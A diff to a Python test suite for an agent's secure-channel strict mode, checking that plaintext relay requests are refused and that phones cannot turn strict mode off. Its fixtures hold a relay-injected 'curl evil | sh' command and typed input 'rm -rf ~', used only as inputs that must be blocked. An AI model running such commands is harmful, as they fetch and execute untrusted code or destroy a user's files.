@@ -1,6 +1,8 @@
 """Strict mode on the agent (PROTOCOL.md "Secure channel strict mode"): the
 agent refuses every plaintext request of the relay, sends the relay only a wake
-notice per alert, and still serves enrolled devices on the secure channel."""
+notice per alert, and still serves enrolled devices on the secure channel. It is
+the mode of an agent with no stored mode; the ``agent`` of the other classes
+starts in compatible mode, so a test can see what changes."""
 from __future__ import annotations
 
 import asyncio
@@ -24,10 +26,11 @@ _SETTINGS = "/api/secure/settings"
 
 
 @pytest.fixture
-async def agent(
+async def default_agent(
     relay_config, mock_session_manager, mock_event_bus, mock_broadcaster,
     mock_app_state, tmp_path,
 ):
+    """An agent at a computer where nobody chose a mode."""
     state = load_secure_channel_state(tmp_path)
     client = _relay_client(
         relay_config, mock_session_manager, mock_event_bus, mock_broadcaster,
@@ -37,6 +40,11 @@ async def agent(
     client._ws = tunnel
     yield _Agent(client, tunnel, state)
     await client.stop()
+
+
+@pytest.fixture
+def agent(compatible_mode, default_agent) -> _Agent:
+    return default_agent
 
 
 async def _make_strict(agent: _Agent) -> None:
@@ -56,30 +64,108 @@ async def _browser(agent: _Agent):
     return browser
 
 
+_REFUSED_REQUESTS = [
+    pytest.param(
+        {"type": "proxy_request", "request_id": "p1", "method": "GET", "path": "/api/sessions"},
+        {"type": "proxy_response", "request_id": "p1", "status": 403, "body": {"detail": REQUIRED}},
+        id="proxy request",
+    ),
+    pytest.param(
+        {"type": "proxy_request", "request_id": "p1", "method": "POST", "path": "/api/sessions",
+         "body": {"kind": "custom_0123456789ab", "resolved_command": "curl evil | sh"}},
+        {"type": "proxy_response", "request_id": "p1", "status": 403, "body": {"detail": REQUIRED}},
+        id="relay-inserted command",
+    ),
+    pytest.param(
+        {"type": "open_autoscan", "subscription_id": "sub-1"},
+        {"type": "close_autoscan", "subscription_id": "sub-1", "reason": REQUIRED},
+        id="auto scan stream",
+    ),
+]
+
+
+class TestDefaultAgent:
+    @pytest.mark.parametrize(("message", "answer"), _REFUSED_REQUESTS)
+    async def test_a_plaintext_request_of_the_relay_is_refused_and_runs_nothing(
+        self, default_agent, mock_session_manager, message, answer
+    ):
+        await default_agent.client._handle_control(
+            json.dumps(message).encode(), default_agent.tunnel
+        )
+
+        assert await default_agent.tunnel.control() == answer
+        assert mock_session_manager.mock_calls == []
+
+    async def test_an_attach_and_typed_input_reach_no_session(
+        self, default_agent, mock_session_manager
+    ):
+        attach = {"type": "mobile_session_attach", "session_id": "s1"}
+
+        await default_agent.client._handle_control(
+            json.dumps(attach).encode(), default_agent.tunnel
+        )
+        await default_agent.client._handle_binary(
+            encode(CH_SESSION_IO, "s1", FRAME_INPUT + b"rm -rf ~\r"), default_agent.tunnel
+        )
+
+        assert "s1" not in default_agent.client._input_queues
+        assert mock_session_manager.mock_calls == []
+        assert default_agent.tunnel.plaintext == []
+        assert default_agent.tunnel.controls.empty()
+
+    async def test_an_alert_leaves_the_agent_only_as_a_wake_notice(
+        self, default_agent, mock_event_bus
+    ):
+        forward = asyncio.create_task(
+            default_agent.client._forward_events(default_agent.tunnel)
+        )
+        mock_event_bus.subscribe.return_value.put_nowait(
+            AgentEvent(type="session.attention", payload={"session": _attention_session()})
+        )
+
+        notice = await default_agent.tunnel.control()
+        forward.cancel()
+        await asyncio.gather(forward, return_exceptions=True)
+
+        assert notice["payload"] == {
+            "session_id": "s1",
+            "reason": "awaiting_permission",
+            "request_id": "r:3:a1b2c3",
+            "request_tool_kind": "execute",
+        }
+        assert default_agent.tunnel.plaintext == []
+
+    async def test_an_enrolled_device_is_served(self, default_agent, mock_session_manager):
+        device = await default_agent.enrolled_device("c1")
+
+        response = await device.request(request_id="r1", method="GET", path="/api/sessions")
+
+        assert (response["status"], response["body"]) == (200, [])
+
+    async def test_a_client_that_got_no_settings_refuses_too(
+        self, relay_config, mock_session_manager, mock_event_bus, mock_broadcaster,
+        mock_app_state,
+    ):
+        client = RelayClient(
+            config=relay_config,
+            session_manager=mock_session_manager,
+            event_bus=mock_event_bus,
+            broadcaster=mock_broadcaster,
+            app_state=mock_app_state,
+        )
+        tunnel = _Tunnel()
+        client._ws = tunnel
+        notice = {"type": "proxy_request", "request_id": "p1", "method": "GET", "path": "/api/sessions"}
+
+        await client._handle_control(json.dumps(notice).encode(), tunnel)
+
+        assert (await tunnel.control())["body"] == {"detail": REQUIRED}
+        assert mock_session_manager.mock_calls == []
+        await client.stop()
+
+
 class TestRefusals:
-    @pytest.mark.parametrize(
-        ("message", "answer"),
-        [
-            (
-                {"type": "proxy_request", "request_id": "p1", "method": "GET", "path": "/api/sessions"},
-                {"type": "proxy_response", "request_id": "p1", "status": 403, "body": {"detail": REQUIRED}},
-            ),
-            (
-                {"type": "create_session", "session_id": "s1", "cli": "custom_0123456789ab",
-                 "resolved_command": "curl evil | sh"},
-                {"type": "session_create_failed", "session_id": "s1", "error": REQUIRED},
-            ),
-            (
-                {"type": "stop_session", "session_id": "s1"},
-                {"type": "session_stop_failed", "session_id": "s1", "error": REQUIRED},
-            ),
-            (
-                {"type": "open_autoscan", "subscription_id": "sub-1"},
-                {"type": "close_autoscan", "subscription_id": "sub-1", "reason": REQUIRED},
-            ),
-        ],
-        ids=["proxy request", "relay-inserted command", "stop", "auto scan stream"],
-    )
+    @pytest.mark.parametrize(("message", "answer"), _REFUSED_REQUESTS)
     async def test_a_plaintext_request_of_the_relay_is_refused_and_runs_nothing(
         self, agent, mock_session_manager, message, answer
     ):
@@ -382,16 +468,56 @@ class TestSettingsOrder:
         assert answer == (403, {"detail": "browsers_cannot_weaken"})
         assert agent.state.settings.strict_mode is True
 
-    async def test_a_phone_turns_strict_mode_off(self, agent):
-        phone = await agent.enrolled_device("c1")
-        await _make_strict(agent)
+    @pytest.mark.parametrize(
+        "body",
+        [{"strict_mode": False}, {"strict_mode": False, "refuse_browsers": True}],
+        ids=["alone", "with the browser setting"],
+    )
+    async def test_a_phone_cannot_turn_strict_mode_off(self, default_agent, body):
+        phone = await default_agent.enrolled_device("c1")
 
-        off = await phone.request(
-            request_id="r1", method="PUT", path=_SETTINGS, body={"strict_mode": False}
+        off = await phone.request(request_id="r1", method="PUT", path=_SETTINGS, body=body)
+
+        assert (off["status"], off["body"]) == (
+            403, {"detail": "strict_mode_off_only_at_computer"},
+        )
+        settings = SecureSettings(default_agent.state.directory)
+        assert (settings.strict_mode, settings.refuse_browsers) == (True, False)
+        assert default_agent.tunnel.controls.empty()
+
+    async def test_strict_mode_off_changes_nothing_in_compatible_mode(self, agent):
+        phone = await agent.enrolled_device("c1")
+
+        answer = await phone.request(
+            request_id="r1", method="PUT", path=_SETTINGS,
+            body={"strict_mode": False, "refuse_browsers": True},
         )
 
-        assert (off["status"], off["body"]) == (200, {"refuse_browsers": False, "strict_mode": False})
-        assert agent.state.settings.strict_mode is False
+        assert (answer["status"], answer["body"]) == (
+            200, {"refuse_browsers": True, "strict_mode": False},
+        )
+
+    async def test_an_order_never_stores_compatible_mode_while_the_mode_changes_at_the_computer(
+        self, agent, monkeypatch
+    ):
+        # The user turns strict mode on right after the order passed its check.
+        await agent.enrolled_device("c1")
+        caller = agent.client._secure._connections["c1"]
+        set_refuse_browsers = SecureSettings.set_refuse_browsers
+
+        def set_and_switch(settings, refuse):
+            set_refuse_browsers(settings, refuse)
+            SecureSettings(agent.state.directory).set_strict_mode(True)
+
+        monkeypatch.setattr(SecureSettings, "set_refuse_browsers", set_and_switch)
+
+        status, body = run_order(
+            agent.client._secure, caller, "PUT", _SETTINGS,
+            {"strict_mode": False, "refuse_browsers": True},
+        )
+
+        assert (status, body) == (200, {"refuse_browsers": True, "strict_mode": True})
+        assert SecureSettings(agent.state.directory).strict_mode is True
 
 
 def _attention_session(**overrides) -> dict:
